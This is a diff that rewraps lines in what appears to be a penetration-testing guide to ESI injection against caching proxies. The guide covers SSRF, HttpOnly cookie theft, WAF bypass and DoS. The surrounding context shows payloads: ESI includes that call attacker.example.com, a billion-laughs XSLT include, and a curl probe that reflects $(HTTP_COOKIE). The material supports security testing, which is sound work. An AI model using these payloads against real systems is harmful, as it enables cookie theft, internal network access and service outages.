@@ -1,15 +1,22 @@
 # ESI Injection: SSRF, Cookie Theft, XSS, and DoS via HTTP Surrogates
 
-Severity: P2 High — HttpOnly bypass, SSRF from surrogate network, account takeover chain
+Severity: P2 High — HttpOnly bypass, SSRF from surrogate network, account
+takeover chain
 CVE: CVE-2018-1000024, CVE-2018-1000027 (Squid DoS)
 
 ## Overview
 
-ESI injection targets HTTP surrogates (reverse proxies, load balancers, caching servers). User input reflected without sanitization → surrogate evaluates injected ESI tags as legitimate. Surrogates can't distinguish legitimate from attacker-injected ESI. Enables: SSRF from surrogate's network position, HttpOnly cookie theft, XSS filter bypass, response header injection, DoS.
+ESI injection targets HTTP surrogates (reverse proxies, load balancers, caching
+servers). User input reflected without sanitization → surrogate evaluates
+injected ESI tags as legitimate. Surrogates can't distinguish legitimate from
+attacker-injected ESI. Enables: SSRF from surrogate's network position, HttpOnly
+cookie theft, XSS filter bypass, response header injection, DoS.
 
-ESI executes at caching/proxy layer — not in browser. This bypasses HttpOnly: cookies read server-side before browser enforcement applies.
+ESI executes at caching/proxy layer — not in browser. This bypasses HttpOnly:
+cookies read server-side before browser enforcement applies.
 
-ESI tags injectable in JSON, CSV, non-HTML content types (no HTML encoding applied).
+ESI tags injectable in JSON, CSV, non-HTML content types (no HTML encoding
+applied).
 
 ---
 
@@ -45,7 +52,8 @@ curl -sI https://target.example.com | grep -iE "surrogate-control|x-cache|via|x-
 
 Notes:
 
-- Varnish: restricts `<esi:include>` to upstream VCL server (no arbitrary SSRF); requires first char to be `<` unless `ESI_DISABLE_XML_CHECK` set
+- Varnish: restricts `<esi:include>` to upstream VCL server (no arbitrary SSRF);
+  requires first char to be `<` unless `ESI_DISABLE_XML_CHECK` set
 - Squid3 (Debian/Ubuntu): ESI enabled by default
 
 ---
@@ -102,7 +110,8 @@ $(HTTP_HOST), $(HTTP_REFERER), $(HTTP_USER_AGENT), $(QUERY_STRING{paramName})
 
 ## Variant 3: WAF Bypass via ESI Comment Syntax
 
-WAF rules match `<esi:include`, `<esi:vars` — ESI comment `<!--esi ... -->` commonly escapes these.
+WAF rules match `<esi:include`, `<esi:vars` — ESI comment `<!--esi ... -->`
+commonly escapes these.
 
 ```http
 # Blocked (WAF matches <esi:include)
@@ -162,13 +171,15 @@ Other Akamai ESI functions: `$url_decode()`, `$set_response_code()`
 
 ## Variant 7: DoS via Parser Exploits
 
-**Squid DoS (CVE-2018-1000024, CVE-2018-1000027):** Malformed ESI tags → null pointer dereference. Patched Jan 2018 (Squid 3.5.27+, 4.0.22+).
+**Squid DoS (CVE-2018-1000024, CVE-2018-1000027):** Malformed ESI tags → null
+pointer dereference. Patched Jan 2018 (Squid 3.5.27+, 4.0.22+).
 
 ```html
 <esi:include src="http://attacker.example.com/"/><!--esi-->
 ```
 
-**Akamai ETS Billion Laughs:** `dca="xslt"` + malicious XSLT with recursive entity expansion → memory exhaustion.
+**Akamai ETS Billion Laughs:** `dca="xslt"` + malicious XSLT with recursive
+entity expansion → memory exhaustion.
 
 ```html
 <esi:include src="http://attacker.example.com/poc.xml" dca="xslt" stylesheet="http://attacker.example.com/billion-laughs.xsl" />
@@ -197,8 +208,10 @@ curl -s "https://target.example.com/page?q=<!--esi+\$(HTTP_COOKIE)+-->" \
 ## Key Takeaways
 
 - ESI is server-side — CSP and HttpOnly provide no protection
-- `$(HTTP_COOKIE)` reads HttpOnly cookies at proxy layer before browser enforcement
+- `$(HTTP_COOKIE)` reads HttpOnly cookies at proxy layer before browser
+  enforcement
 - Vendor matrix determines which variants apply — always ID surrogate first
 - WAF rules targeting `<esi:` prefix insufficient — comment syntax bypasses them
 - Any reflected parameter in scope, including JSON/CSV responses
-- Systemic: ESI injection on one endpoint → test all subdomains on same caching layer
+- Systemic: ESI injection on one endpoint → test all subdomains on same caching
+  layer
